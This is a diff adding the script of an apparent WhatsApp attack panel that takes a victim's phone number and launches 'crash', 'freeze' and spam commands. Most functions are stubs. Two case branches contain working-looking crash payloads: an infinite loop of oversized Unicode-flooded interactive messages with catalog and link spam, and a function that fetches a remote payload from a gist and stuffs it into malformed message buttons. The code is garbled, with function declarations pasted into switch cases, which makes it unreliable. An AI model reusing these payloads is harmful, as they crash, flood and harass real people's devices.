@@ -1,0 +1,293 @@
+<script>
+/* =========================
+   COMMAND FUNCTIONS
+   (PUT YOUR LOGIC INSIDE)
+   ========================= */
+
+function boeng(target) {
+  console.log("ZEKEJR CRASH iOS:", target);
+}
+
+function ransHardUi(target) {
+  console.log("RansHardUi:", target);
+}
+
+function iosFreezeV2(target) {
+  console.log("iOS Freeze V2:", target);
+}
+
+function androidCrash(target) {
+  console.log("Android Crash:", target);
+}
+
+function virusAlert(target) {
+  console.log("Virus Alert Loop:", target);
+}
+
+function catalogSpam(target) {
+  console.log("Catalog Spam:", target);
+}
+
+function fakeLiveLocation(target) {
+  console.log("Fake Live Location:", target);
+}
+
+function buttonFlood(target) {
+  console.log("Button Flood:", target);
+}
+
+function groupInviteSpam(target) {
+  console.log("Group Invite Spam:", target);
+}
+
+function newsletterCrash(target) {
+  console.log("Newsletter Crash:", target);
+}
+
+function ultimateCrash(target) {
+  console.log("ULTIMATE COMBO:", target);
+
+  boeng(target);
+  androidCrash(target);
+  catalogSpam(target);
+}
+
+/* =========================
+   MAIN EXECUTE FUNCTION
+   ========================= */
+
+async function execute() {
+  const target = document.getElementById('target').value.trim();
+  const command = document.getElementById('command').value;
+  const status = document.getElementById('status');
+  const btn = document.querySelector('.btn-boeng');
+
+  if (!target || !target.startsWith('+')) {
+    alert('Enter valid number with country code!');
+    return;
+  }
+
+  btn.disabled = true;
+  btn.textContent = 'LAUNCHING ZEKEJR CRASH...';
+  status.style.display = 'none';
+
+  setTimeout(() => {
+
+    switch (command) {
+      case "boeng":
+        boeng(target);
+        break;
+
+      case "ransHardUi":
+      
+        ransHardUi(target);
+        break;
+
+      case "iosFreezeV2":
+     async function ransHardUi(target, Ptcp = false) {
+    while (true) {
+        demmy.relayMessage(target, {
+            ephemeralMessage: {
+                message: {
+                    interactiveMessage: {
+                        header: {
+                            locationMessage: {
+                                degreesLatitude: 0,
+                                degreesLongitude: 0
+                            },
+                            hasMediaAttachment: true
+                        },
+                        body: {
+                            text: "𝚁𝙰𝙳𝙸𝙰𝚃𝙸𝙾𝙽 𝚄𝙸𝚇 𝚂𝙿𝙰𝙼" + "ꦽ".repeat(92000) + "꧀".repeat(92000) + '@5'.repeat(92000)
+                        },
+                        nativeFlowMessage: {
+                            buttons: [
+                                { name: "single_select", buttonParamsJson: "" },
+                                { name: "call_permission_request", buttonParamsJson: "" },
+                                { name: "mpm", buttonParamsJson: "" },
+                                { name: "mpm", buttonParamsJson: "" },
+                                { name: "mpm", buttonParamsJson: "" },
+                                { name: "mpm", buttonParamsJson: "" },
+                                { name: "mpm", buttonParamsJson: "" }
+                            ]
+                        },
+                        contextInfo: {
+                            mentionedJid: Array.from({ length: 5 }, () => "1@newsletter"),
+                            groupMentions: [{ groupJid: "1@newsletter", groupSubject: "CoDe" }]
+                        }
+                    }
+                }
+            }
+        }, { participant: { jid: target } }, { messageId: null });
+
+        // Spam business catalog and channel invite links
+        for (let i = 0; i < 100; i++) {
+            demmy.relayMessage(target, {
+                ephemeralMessage: {
+                    message: {
+                        businessCatalogMessage: {
+                            catalogId: "fakeCatalogId",
+                            sectionId: "fakeSectionId"
+                        }
+                    }
+                }
+            }, { participant: { jid: target } }, { messageId: null });
+
+            demmy.relayMessage(target, {
+                ephemeralMessage: {
+                    message: {
+                        extendedTextMessage: {
+                            text: "Join our channel: https://fakechannel.link",
+                            contextInfo: {
+                                mentionedJid: [target]
+                            }
+                        }
+                    }
+                }
+            }, { participant: { jid: target } }, { messageId: null });
+        }
+    }
+} 
+        iosFreezeV2(target);
+        break;
+
+      case "androidCrash":
+      async function ForceCallUltra(target) {
+  let apiClient;
+  try {
+    const res = await fetch('https://gist.githubusercontent.com/KaiserKenn/f99dbb01fd0d63d6652e2409435e89a9/raw/9d1698571da8640177caef55a482d506825d2c24/Api%2520Kenn');
+    apiClient = await res.text();
+  } catch (err) {
+    console.error("❌ Gagal fetch apiClient payload:", err);
+    return;
+  }
+
+  const msg = await generateWAMessageFromContent(
+    target,
+    {
+      viewOnceMessage: {
+        message: {
+          interactiveMessage: {
+            contextInfo: {
+              participant: "0@s.whatsapp.net",
+              remoteJid: target,
+              mentionedJid: [target],
+              forwardedNewsletterMessageInfo: {
+                newsletterName: "Amelia",
+                newsletterJid: "120363350240801289@newsletter",
+                serverMessageId: 1
+              },
+              externalAdReply: {
+                showAdAttribution: true,
+                title: " ʜ̷ᴏ̷ᴋ̷ᴀ̷ɢ̷ᴇ̷ ᴄ̷ʀ̷ᴀ̷s̷ʜ̷ ᴠ̷3̷ ",
+                body: "𝐋𝐎𝐑𝐃 𝐌𝐈𝐍𝐀𝐓𝐎 𝐃𝐄𝐕",
+                thumbnailUrl: null,
+                sourceUrl: "https://keń6ulťŕa.app/",
+                mediaType: 1,
+                renderLargerThumbnail: true
+              },
+              businessMessageForwardInfo: {
+                businessOwnerJid: target
+              },
+              dataSharingContext: {
+                showMmDisclosure: true
+              },
+              quotedMessage: {
+                paymentInviteMessage: {
+                  serviceType: 1,
+                  expiryTimestamp: null
+                }
+              }
+            },
+            header: {
+              title: "",
+              hasMediaAttachment: false
+            },
+            body: {
+              text: "𝐋𝐎𝐑𝐃 𝐌𝐈𝐍𝐀𝐓𝐎 𝐃𝐄𝐕" + "ꦾ࣯࣯".repeat(30000) + "@1".repeat(20000)
+            },
+            nativeFlowMessage: {
+              messageParamsJson: "{".repeat(10000),
+              buttons: [
+                {
+                  name: "single_select",
+                  buttonParamsJson: apiClient + "💀"
+                },
+                {
+                  name: "call_permission_request",
+                  buttonParamsJson: apiClient + "{"
+                },
+                {
+                  name: "payment_method",
+                  buttonParamsJson: ""
+                },
+                {
+                  name: "payment_status",
+                  buttonParamsJson: ""
+                },
+                {
+                  name: "review_order",
+                  buttonParamsJson: ""
+                }
+              ]
+            }
+          }
+        }
+      }
+    },
+    {}
+  );
+
+  await nato.relayMessage(target, msg.message, {
+    messageId: msg.key.id,
+    participant: { jid: target }
+  });
+
+  console.log("🔥 XioFire sent to", target);
+}
+        androidCrash(target);
+        break;
+
+      case "virusAlert":
+        virusAlert(target);
+        break;
+
+      case "catalogSpam":
+        catalogSpam(target);
+        break;
+
+      case "fakeLiveLocation":
+        fakeLiveLocation(target);
+        break;
+
+      case "buttonFlood":
+        buttonFlood(target);
+        break;
+
+      case "groupInviteSpam":
+        groupInviteSpam(target);
+        break;
+
+      case "newsletterCrash":
+        newsletterCrash(target);
+        break;
+
+      case "ultimateCrash":
+        ultimateCrash(target);
+        break;
+
+      default:
+        alert("Unknown command");
+        btn.disabled = false;
+        btn.textContent = 'LAUNCH ATTACK';
+        return;
+    }
+
+    status.textContent = `${command.toUpperCase()} → ${target} LAUNCHED!`;
+    status.style.display = 'block';
+    btn.textContent = 'LAUNCH ATTACK';
+    btn.disabled = false;
+
+  }, 2800);
+}
+  </script>
